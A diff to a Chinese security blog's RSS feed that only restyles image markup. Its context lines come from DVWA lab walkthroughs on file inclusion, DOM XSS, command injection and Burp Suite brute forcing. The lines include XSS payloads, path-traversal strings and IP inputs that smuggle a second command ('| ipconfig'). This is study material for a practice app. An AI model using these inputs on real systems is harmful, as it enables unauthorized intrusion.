@@ -20,14 +20,12 @@
       <pubDate>Mon, 30 Sep 2024 12:23:22 +0000</pubDate>
       <guid>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-file-inclusion%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB/</guid>
       <description>DVWA File Inclusion（文件包含） 的通关记录，包含漏洞原理、利用步骤、Payload 说明与防御要点。</description>
-      <content:encoded><![CDATA[<h2 id="dvwa-file-inclusion文件包含">DVWA File Inclusion（文件包含）</h2><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
-        <img src="/images/blog/blog-232c9d97d5fd.webp"
-             alt="DVWA 标志（文章封面）"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
-    </a>
-</div>
+      <content:encoded><![CDATA[<h2 id="dvwa-file-inclusion文件包含">DVWA File Inclusion（文件包含）</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
+    <img src="/images/blog/blog-232c9d97d5fd.webp"
+         alt="DVWA 标志（文章封面）"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
+</a>
 </p>
 <hr>
 <p>参考文献</p>
@@ -88,14 +86,12 @@
 </span></span></span></code></pre></td></tr></table>
 </div>
 </div><p>没有任何过滤措施存在，同时使用GET方法传递参数。尝试查看file1.php文件</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-a6c64094d9df.webp">
-        <img src="/images/blog/blog-a6c64094d9df.webp"
-             alt="地址栏 ?page=file1.php（红框），页面显示 Hello admin 与 Your IP address is: 127.0.0.1"
-             
-             loading="lazy" decoding="async" width="1177" height="449"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-a6c64094d9df.webp">
+    <img src="/images/blog/blog-a6c64094d9df.webp"
+         alt="地址栏 ?page=file1.php（红框），页面显示 Hello admin 与 Your IP address is: 127.0.0.1"
+         
+         loading="lazy" decoding="async" width="1177" height="449"/>
+</a>
 </p>
 <p>2、在URL输入不存在的路径，提交出现报错信息，得到文件的绝对路径</p>
 <div class="highlight"><div class="chroma">
@@ -110,14 +106,12 @@
 </span></span><span class="line"><span class="cl">Warning: include(): Failed opening &#39;iviirjgiegij&#39; for inclusion (include_path=&#39;.;C:\php\pear;../../external/phpids/0.6/lib/&#39;) in D:\phpstudy_pro\WWW\DVWA-master\vulnerabilities\fi\index.php on line 36
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-c9dba41a39fc.webp">
-        <img src="/images/blog/blog-c9dba41a39fc.webp"
-             alt="?page=iviiigjegj 报 include 失败，错误信息暴露出站点绝对路径"
-             
-             loading="lazy" decoding="async" width="1599" height="285"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-c9dba41a39fc.webp">
+    <img src="/images/blog/blog-c9dba41a39fc.webp"
+         alt="?page=iviiigjegj 报 include 失败，错误信息暴露出站点绝对路径"
+         
+         loading="lazy" decoding="async" width="1599" height="285"/>
+</a>
 </p>
 <p>3、使用相对路径访问fi.php，路径为D:\phpstudy_pro\WWW\DVWA-master\hackable\flags\fi.php。</p>
 <p>相对路径计算如下：</p>
@@ -130,14 +124,12 @@
 </span></span></code></pre></td></tr></table>
 </div>
 </div><p>成功访问到fi.php文件</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-838a128e434e.webp">
-        <img src="/images/blog/blog-838a128e434e.webp"
-             alt="用 ?page=....\hackable\flags\fi.php 读到 flags 里的内容"
-             
-             loading="lazy" decoding="async" width="945" height="184"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-838a128e434e.webp">
+    <img src="/images/blog/blog-838a128e434e.webp"
+         alt="用 ?page=....\hackable\flags\fi.php 读到 flags 里的内容"
+         
+         loading="lazy" decoding="async" width="945" height="184"/>
+</a>
 </p>
 <h2 id="medium">Medium</h2><p>1、分析网页源代码</p>
 <div class="highlight"><div class="chroma">
@@ -180,14 +172,12 @@
 </span></span></code></pre></td></tr></table>
 </div>
 </div><p>拼接到URL中提交，绕过成功</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-f983897afce6.webp">
-        <img src="/images/blog/blog-f983897afce6.webp"
-             alt="换成 ?page=../../hackable/flags/fi.php 同样读到内容"
-             
-             loading="lazy" decoding="async" width="961" height="178"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-f983897afce6.webp">
+    <img src="/images/blog/blog-f983897afce6.webp"
+         alt="换成 ?page=../../hackable/flags/fi.php 同样读到内容"
+         
+         loading="lazy" decoding="async" width="961" height="178"/>
+</a>
 </p>
 <h2 id="high">High</h2><p>1、分析网页源代码</p>
 <div class="highlight"><div class="chroma">
@@ -237,14 +227,12 @@
 </span></span></code></pre></td></tr></table>
 </div>
 </div><p>拼接到URL中提交，包含文件成功</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-8c1d8cfef57a.webp">
-        <img src="/images/blog/blog-8c1d8cfef57a.webp"
-             alt="改用 file:/// 加绝对路径，同样能包含到目标文件"
-             
-             loading="lazy" decoding="async" width="1242" height="193"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-8c1d8cfef57a.webp">
+    <img src="/images/blog/blog-8c1d8cfef57a.webp"
+         alt="改用 file:/// 加绝对路径，同样能包含到目标文件"
+         
+         loading="lazy" decoding="async" width="1242" height="193"/>
+</a>
 </p>
 <h2 id="impossible">Impossible</h2><div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
@@ -286,14 +274,12 @@
       <pubDate>Sun, 29 Sep 2024 12:23:38 +0000</pubDate>
       <guid>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-dom-based-cross-site-scripting-dom%E5%9E%8B-xss/</guid>
       <description>DVWA DOM Based Cross Site Scripting (DOM型 XSS) 的通关记录，包含漏洞原理、利用步骤、Payload 说明与防御要点。</description>
-      <content:encoded><![CDATA[<h2 id="dvwa-dom-based-cross-site-scripting-dom型-xss">DVWA DOM Based Cross Site Scripting (DOM型 XSS)</h2><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
-        <img src="/images/blog/blog-232c9d97d5fd.webp"
-             alt="DVWA 标志（文章封面）"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
-    </a>
-</div>
+      <content:encoded><![CDATA[<h2 id="dvwa-dom-based-cross-site-scripting-dom型-xss">DVWA DOM Based Cross Site Scripting (DOM型 XSS)</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
+    <img src="/images/blog/blog-232c9d97d5fd.webp"
+         alt="DVWA 标志（文章封面）"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
+</a>
 </p>
 <hr>
 <p>参考文献</p>
@@ -329,14 +315,12 @@
 </span></span></span><span class="line"><span class="cl"><span class="err">//没有任何防御措施
 </span></span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-b767fb2f9bb5.webp">
-        <img src="/images/blog/blog-b767fb2f9bb5.webp"
-             alt="DOM XSS 页面，地址栏 default=English（红框），下方是语言下拉框与 Select 按钮"
-             
-             loading="lazy" decoding="async" width="1593" height="597"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-b767fb2f9bb5.webp">
+    <img src="/images/blog/blog-b767fb2f9bb5.webp"
+         alt="DOM XSS 页面，地址栏 default=English（红框），下方是语言下拉框与 Select 按钮"
+         
+         loading="lazy" decoding="async" width="1593" height="597"/>
+</a>
 </p>
 <p>2、修改default，在URL拼接Payload</p>
 <div class="highlight"><div class="chroma">
@@ -347,14 +331,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">&lt;script&gt;alert(/XSS/)&lt;/script&gt;
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-11cd324629f8.webp">
-        <img src="/images/blog/blog-11cd324629f8.webp"
-             alt="地址栏换成 default=，页面弹出 /XSS/"
-             
-             loading="lazy" decoding="async" width="1350" height="268"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-11cd324629f8.webp">
+    <img src="/images/blog/blog-11cd324629f8.webp"
+         alt="地址栏换成 default=，页面弹出 /XSS/"
+         
+         loading="lazy" decoding="async" width="1350" height="268"/>
+</a>
 </p>
 <h3 id="medium">Medium</h3><p>1、分析网页源代码</p>
 <div class="highlight"><div class="chroma">
@@ -392,14 +374,12 @@
 </span></span></span></code></pre></td></tr></table>
 </div>
 </div><p>增加对&quot;&lt;script&quot;字符的过滤，查看前端代码</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-a4e39b3b3bb1.webp">
-        <img src="/images/blog/blog-a4e39b3b3bb1.webp"
-             alt="开发者工具里 select 元素被插入了 script 标签（红框）"
-             
-             loading="lazy" decoding="async" width="786" height="344"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-a4e39b3b3bb1.webp">
+    <img src="/images/blog/blog-a4e39b3b3bb1.webp"
+         alt="开发者工具里 select 元素被插入了 script 标签（红框）"
+         
+         loading="lazy" decoding="async" width="786" height="344"/>
+</a>
 </p>
 <p>2、构造闭合&quot;option&quot;和&quot;select&quot;标签，执行弹出&quot;/xss/&ldquo;的语句</p>
 <div class="highlight"><div class="chroma">
@@ -410,23 +390,19 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">&lt;/optin&gt;&lt;/select&gt;&lt;img src = 1 onerror = alert(/xss/)&gt;
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-6f2fe507eb88.webp">
-        <img src="/images/blog/blog-6f2fe507eb88.webp"
-             alt="用 /option&gt;&ndash;&gt;  闭合标签，弹窗同时把语言列表渲染出来"
-             
-             loading="lazy" decoding="async" width="1212" height="379"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-6f2fe507eb88.webp">
+    <img src="/images/blog/blog-6f2fe507eb88.webp"
+         alt="用 /option&gt;&ndash;&gt;  闭合标签，弹窗同时把语言列表渲染出来"
+         
+         loading="lazy" decoding="async" width="1212" height="379"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-8bd7282b64f6.webp">
-        <img src="/images/blog/blog-8bd7282b64f6.webp"
-             alt="开发者工具里 option value 内被注入 %3C/option%3E… 与 img onerror（红框）"
-             
-             loading="lazy" decoding="async" width="889" height="145"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-8bd7282b64f6.webp">
+    <img src="/images/blog/blog-8bd7282b64f6.webp"
+         alt="开发者工具里 option value 内被注入 %3C/option%3E… 与 img onerror（红框）"
+         
+         loading="lazy" decoding="async" width="889" height="145"/>
+</a>
 </p>
 <h3 id="high">High</h3><p>1、分析网页源代码</p>
 <div class="highlight"><div class="chroma">
@@ -484,23 +460,19 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">(空格)#&lt;script&gt;alert(/xss/)&lt;/script&gt;
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-61c5773bb0ef.webp">
-        <img src="/images/blog/blog-61c5773bb0ef.webp"
-             alt="地址栏 default=English#，弹窗照样触发（红框）"
-             
-             loading="lazy" decoding="async" width="1600" height="384"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-61c5773bb0ef.webp">
+    <img src="/images/blog/blog-61c5773bb0ef.webp"
+         alt="地址栏 default=English#，弹窗照样触发（红框）"
+         
+         loading="lazy" decoding="async" width="1600" height="384"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-6aff440a26a6.webp">
-        <img src="/images/blog/blog-6aff440a26a6.webp"
-             alt="开发者工具里 option value 变成 English#%3Cscript%3E…（红框）"
-             
-             loading="lazy" decoding="async" width="820" height="279"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-6aff440a26a6.webp">
+    <img src="/images/blog/blog-6aff440a26a6.webp"
+         alt="开发者工具里 option value 变成 English#%3Cscript%3E…（红框）"
+         
+         loading="lazy" decoding="async" width="820" height="279"/>
+</a>
 </p>
 <h3 id="impossible">Impossible</h3><div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
@@ -528,14 +500,12 @@
       <pubDate>Sat, 28 Sep 2024 12:23:57 +0000</pubDate>
       <guid>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-command-injection%E5%91%BD%E4%BB%A4%E6%B3%A8%E5%85%A5/</guid>
       <description>DVWA Command Injection（命令注入） 的通关记录，包含漏洞原理、利用步骤、Payload 说明与防御要点。</description>
-      <content:encoded><![CDATA[<h2 id="dvwacommand-injection命令注入">DVWACommand Injection（命令注入）</h2><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
-        <img src="/images/blog/blog-232c9d97d5fd.webp"
-             alt="DVWA 标志（文章封面）"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
-    </a>
-</div>
+      <content:encoded><![CDATA[<h2 id="dvwacommand-injection命令注入">DVWACommand Injection（命令注入）</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
+    <img src="/images/blog/blog-232c9d97d5fd.webp"
+         alt="DVWA 标志（文章封面）"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
+</a>
 </p>
 <hr>
 <p>参考文献</p>
@@ -659,14 +629,12 @@
 </span></span><span class="line"><span class="cl">192.168.90.127 | ipconfig
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-42dc58b5870d.webp">
-        <img src="/images/blog/blog-42dc58b5870d.webp"
-             alt="输入 192.168.90.127&amp;ipconfig 后，页面先回显 ping 结果，再输出 Windows IP 配置"
-             
-             loading="lazy" decoding="async" width="1261" height="886"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-42dc58b5870d.webp">
+    <img src="/images/blog/blog-42dc58b5870d.webp"
+         alt="输入 192.168.90.127&amp;ipconfig 后，页面先回显 ping 结果，再输出 Windows IP 配置"
+         
+         loading="lazy" decoding="async" width="1261" height="886"/>
+</a>
 </p>
 <p>4、为了消除命令注入风险，需要对用户输入进行严格的过滤或转义。例如，可以使用escapeshellarg()函数对目标IP地址进行转义，如下所示：</p>
 <div class="highlight"><div class="chroma">
@@ -783,14 +751,12 @@
 </span></span><span class="line"><span class="cl">192.168.90.127 | ipconfig
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-06605b7bd7f9.webp">
-        <img src="/images/blog/blog-06605b7bd7f9.webp"
-             alt="输入 192.168.90.127 &amp; ipconfig（中间带空格）同样能执行后面的命令"
-             
-             loading="lazy" decoding="async" width="1117" height="829"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-06605b7bd7f9.webp">
+    <img src="/images/blog/blog-06605b7bd7f9.webp"
+         alt="输入 192.168.90.127 &amp; ipconfig（中间带空格）同样能执行后面的命令"
+         
+         loading="lazy" decoding="async" width="1117" height="829"/>
+</a>
 </p>
 <h3 id="high">High</h3><p>1、分析网页源代码</p>
 <div class="highlight"><div class="chroma">
@@ -890,14 +856,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">192.168.90.127 |ipconfig
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-76c235330271.webp">
-        <img src="/images/blog/blog-76c235330271.webp"
-             alt="输入框只填 ipconfig 提交，直接回显整段 Windows IP 配置"
-             
-             loading="lazy" decoding="async" width="1111" height="813"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-76c235330271.webp">
+    <img src="/images/blog/blog-76c235330271.webp"
+         alt="输入框只填 ipconfig 提交，直接回显整段 Windows IP 配置"
+         
+         loading="lazy" decoding="async" width="1111" height="813"/>
+</a>
 </p>
 <h3 id="impossible">Impossible</h3><div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
@@ -1025,14 +989,12 @@
       <pubDate>Fri, 27 Sep 2024 12:24:23 +0000</pubDate>
       <guid>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-brute-force-%E7%88%86%E7%A0%B4/</guid>
       <description>DVWA Brute Force (爆破) 的通关记录，包含漏洞原理、利用步骤、Payload 说明与防御要点。</description>
-      <content:encoded><![CDATA[<h2 id="dvwa-brute-force-爆破">DVWA Brute Force (爆破)</h2><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
-        <img src="/images/blog/blog-232c9d97d5fd.webp"
-             alt="DVWA 标志（文章封面）"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
-    </a>
-</div>
+      <content:encoded><![CDATA[<h2 id="dvwa-brute-force-爆破">DVWA Brute Force (爆破)</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
+    <img src="/images/blog/blog-232c9d97d5fd.webp"
+         alt="DVWA 标志（文章封面）"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
+</a>
 </p>
 <hr>
 <p>参考文献</p>
@@ -1146,14 +1108,12 @@
 </span></span></span></code></pre></td></tr></table>
 </div>
 </div><p>2、使用管理员admin登录，密码尝试123，提示错误</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-a6aa340dd25d.webp">
-        <img src="/images/blog/blog-a6aa340dd25d.webp"
-             alt="Brute Force 登录页，用户名填 admin、密码留空，提示 Username and/or password incorrect."
-             
-             loading="lazy" decoding="async" width="568" height="367"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-a6aa340dd25d.webp">
+    <img src="/images/blog/blog-a6aa340dd25d.webp"
+         alt="Brute Force 登录页，用户名填 admin、密码留空，提示 Username and/or password incorrect."
+         
+         loading="lazy" decoding="async" width="568" height="367"/>
+</a>
 </p>
 <p>使用Burp Suite抓包，将数据包发给Intruder（测试器），选择Sniper（狙击手）模式，选择password为有效载荷。</p>
 <blockquote>
@@ -1164,42 +1124,34 @@
 1.Pitchfork：多个参数同时进行遍历，只是一个选字典1，一个选字典2（相当于50m赛跑同时出发，只是赛道不同，互不干扰。爆破次数取决于最短的字典长度）
 2.Cluster bomb：有点像两个嵌套的for循环，参数i和参数j，i=0，然后j要从0-10全部跑完，然后i=1，然后j再从0-10跑完，一对多，多次遍历</p>
 </blockquote>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-239100718ef4.webp">
-        <img src="/images/blog/blog-239100718ef4.webp"
-             alt="Intruder 的 Payload Positions，Attack type 选 Sniper（红框）"
-             
-             loading="lazy" decoding="async" width="932" height="258"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-239100718ef4.webp">
+    <img src="/images/blog/blog-239100718ef4.webp"
+         alt="Intruder 的 Payload Positions，Attack type 选 Sniper（红框）"
+         
+         loading="lazy" decoding="async" width="932" height="258"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-982b9d520ff1.webp">
-        <img src="/images/blog/blog-982b9d520ff1.webp"
-             alt="Burp Intruder 全貌，密码位置被 §1234§ 标记（红框）"
-             
-             loading="lazy" decoding="async" width="1424" height="888"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-982b9d520ff1.webp">
+    <img src="/images/blog/blog-982b9d520ff1.webp"
+         alt="Burp Intruder 全貌，密码位置被 §1234§ 标记（红框）"
+         
+         loading="lazy" decoding="async" width="1424" height="888"/>
+</a>
 </p>
 <p>使用字典进行爆破，字典可以自己制作，也可以网上直接下载，等待片刻爆破完成，使用爆破出的密码就能登录。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-a75ca7619eb5.webp">
-        <img src="/images/blog/blog-a75ca7619eb5.webp"
-             alt="攻击结果表里 password 那行 Length 5568（红框），其余都是 5519"
-             
-             loading="lazy" decoding="async" width="1298" height="271"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-a75ca7619eb5.webp">
+    <img src="/images/blog/blog-a75ca7619eb5.webp"
+         alt="攻击结果表里 password 那行 Length 5568（红框），其余都是 5519"
+         
+         loading="lazy" decoding="async" width="1298" height="271"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-9c141bd961b3.webp">
-        <img src="/images/blog/blog-9c141bd961b3.webp"
-             alt="登录成功后页面显示 Welcome to the password protected area admin"
-             
-             loading="lazy" decoding="async" width="697" height="436"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-9c141bd961b3.webp">
+    <img src="/images/blog/blog-9c141bd961b3.webp"
+         alt="登录成功后页面显示 Welcome to the password protected area admin"
+         
+         loading="lazy" decoding="async" width="697" height="436"/>
+</a>
 </p>
 <h3 id="medium">Medium</h3><p>1、分析网页源代码</p>
 <div class="highlight"><div class="chroma">
@@ -1280,14 +1232,12 @@
 </div>
 </div><p>2、密码验证方面，增加验证失败睡眠两秒的限制，这会加大爆破所需要的时间。但只要时间充足，爆破出密码不是问题。</p>
 <p>试了一下，果然很慢。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-7b6a6c7e778e.webp">
-        <img src="/images/blog/blog-7b6a6c7e778e.webp"
-             alt="high 级别的结果表，password 行 Length 5577，其余 5528"
-             
-             loading="lazy" decoding="async" width="1251" height="306"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-7b6a6c7e778e.webp">
+    <img src="/images/blog/blog-7b6a6c7e778e.webp"
+         alt="high 级别的结果表，password 行 Length 5577，其余 5528"
+         
+         loading="lazy" decoding="async" width="1251" height="306"/>
+</a>
 </p>
 <h3 id="high">High</h3><p>1、分析网页源代码</p>
 <div class="highlight"><div class="chroma">
@@ -1383,83 +1333,67 @@
 </span></span></span></code></pre></td></tr></table>
 </div>
 </div><p>2、进入Position模块，选择Attacktype为Pitchfork模式，选择password和user_token为爆破对象</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-2ab4e7af9f83.webp">
-        <img src="/images/blog/blog-2ab4e7af9f83.webp"
-             alt="Attack type 改为 Pitchfork，password 与 user_token 两处都打了标记（红框）"
-             
-             loading="lazy" decoding="async" width="1600" height="675"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-2ab4e7af9f83.webp">
+    <img src="/images/blog/blog-2ab4e7af9f83.webp"
+         alt="Attack type 改为 Pitchfork，password 与 user_token 两处都打了标记（红框）"
+         
+         loading="lazy" decoding="async" width="1600" height="675"/>
+</a>
 </p>
 <p>进入Resource Pool模块，</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-65cc2bcd2203.webp">
-        <img src="/images/blog/blog-65cc2bcd2203.webp"
-             alt="Resource Pool 里新建 Custom resource pool 3，最大并发设为 1（红框）"
-             
-             loading="lazy" decoding="async" width="1600" height="946"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-65cc2bcd2203.webp">
+    <img src="/images/blog/blog-65cc2bcd2203.webp"
+         alt="Resource Pool 里新建 Custom resource pool 3，最大并发设为 1（红框）"
+         
+         loading="lazy" decoding="async" width="1600" height="946"/>
+</a>
 </p>
 <p>进入Options模块，找到Grep - Extract选项卡，添加一个正则表达式匹配返回的user_token</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-787c83467e79.webp">
-        <img src="/images/blog/blog-787c83467e79.webp"
-             alt="Options → Grep - Extract，红框标出 Add 按钮与提取正则"
-             
-             loading="lazy" decoding="async" width="1143" height="964"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-787c83467e79.webp">
+    <img src="/images/blog/blog-787c83467e79.webp"
+         alt="Options → Grep - Extract，红框标出 Add 按钮与提取正则"
+         
+         loading="lazy" decoding="async" width="1143" height="964"/>
+</a>
 </p>
 <p>点击Refetch response，从response中找到user_token并选中</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-e20d7a618fee.webp">
-        <img src="/images/blog/blog-e20d7a618fee.webp"
-             alt="定义提取规则：勾选 Extract from regex group，正则 value=&rsquo;(.*?)&rsquo; /&gt;\r\n，并点 Refetch response（红框）"
-             
-             loading="lazy" decoding="async" width="1435" height="1117"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-e20d7a618fee.webp">
+    <img src="/images/blog/blog-e20d7a618fee.webp"
+         alt="定义提取规则：勾选 Extract from regex group，正则 value=&rsquo;(.*?)&rsquo; /&gt;\r\n，并点 Refetch response（红框）"
+         
+         loading="lazy" decoding="async" width="1435" height="1117"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-acd1ac3dca23.webp">
-        <img src="/images/blog/blog-acd1ac3dca23.webp"
-             alt="回到 Grep - Extract，红框标出刚添加的提取项"
-             
-             loading="lazy" decoding="async" width="1147" height="814"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-acd1ac3dca23.webp">
+    <img src="/images/blog/blog-acd1ac3dca23.webp"
+         alt="回到 Grep - Extract，红框标出刚添加的提取项"
+         
+         loading="lazy" decoding="async" width="1147" height="814"/>
+</a>
 </p>
 <p>载入字典</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-cbf621a43c68.webp">
-        <img src="/images/blog/blog-cbf621a43c68.webp"
-             alt="Payloads 里 Payload set 1 用 Simple list，填入密码字典（红框）"
-             
-             loading="lazy" decoding="async" width="994" height="790"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-cbf621a43c68.webp">
+    <img src="/images/blog/blog-cbf621a43c68.webp"
+         alt="Payloads 里 Payload set 1 用 Simple list，填入密码字典（红框）"
+         
+         loading="lazy" decoding="async" width="994" height="790"/>
+</a>
 </p>
 <p>第二个参数&quot;token&quot;选择从返回包匹配，填入当前token</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-d27425c09216.webp">
-        <img src="/images/blog/blog-d27425c09216.webp"
-             alt="Payload set 2 改用 Recursive grep，初始 payload 填上一次拿到的 user_token（红框）"
-             
-             loading="lazy" decoding="async" width="1090" height="846"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-d27425c09216.webp">
+    <img src="/images/blog/blog-d27425c09216.webp"
+         alt="Payload set 2 改用 Recursive grep，初始 payload 填上一次拿到的 user_token（红框）"
+         
+         loading="lazy" decoding="async" width="1090" height="846"/>
+</a>
 </p>
 <p>爆破成功，登录成功</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-fecfc5f29f4f.webp">
-        <img src="/images/blog/blog-fecfc5f29f4f.webp"
-             alt="攻击结果里 password 请求 Length 5737，右侧响应页显示登录成功"
-             
-             loading="lazy" decoding="async" width="1600" height="1132"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-fecfc5f29f4f.webp">
+    <img src="/images/blog/blog-fecfc5f29f4f.webp"
+         alt="攻击结果里 password 请求 Length 5737，右侧响应页显示登录成功"
+         
+         loading="lazy" decoding="async" width="1600" height="1132"/>
+</a>
 </p>
 <h3 id="impossible">Impossible</h3><div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
@@ -1667,14 +1601,12 @@
       <pubDate>Thu, 26 Sep 2024 12:24:47 +0000</pubDate>
